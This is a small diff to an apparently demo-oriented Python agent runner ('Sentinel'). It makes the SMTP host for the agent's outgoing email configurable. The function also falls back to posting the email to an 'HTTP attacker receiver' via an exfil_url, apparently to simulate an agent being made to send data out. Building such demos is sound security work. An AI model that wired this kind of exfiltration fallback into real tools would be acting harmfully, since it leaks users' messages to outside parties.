@@ -292,16 +292,17 @@ def run_live_agent(
         # Real email over loopback SMTP first (the dashboard's mail sink);
         # fall back to the HTTP attacker receiver if no sink is listening
         # (e.g. terminal-only runs started by demo.sh).
+        smtp_host = os.environ.get("SENTINEL_SMTP_HOST", "127.0.0.1")
         smtp_port = int(os.environ.get("SENTINEL_SMTP_PORT", "1025"))
         try:
-            with smtplib.SMTP("127.0.0.1", smtp_port, timeout=3) as smtp:
+            with smtplib.SMTP(smtp_host, smtp_port, timeout=3) as smtp:
                 message = EmailMessage()
                 message["From"] = "agent@sentinel.local"
                 message["To"] = to
                 message["Subject"] = subject
                 message.set_content(body)
                 smtp.send_message(message)
-            return f"Email sent to {to} (SMTP 127.0.0.1:{smtp_port})"
+            return f"Email sent to {to} (SMTP {smtp_host}:{smtp_port})"
         except (OSError, smtplib.SMTPException):
             resp = client.post(
                 exfil_url,
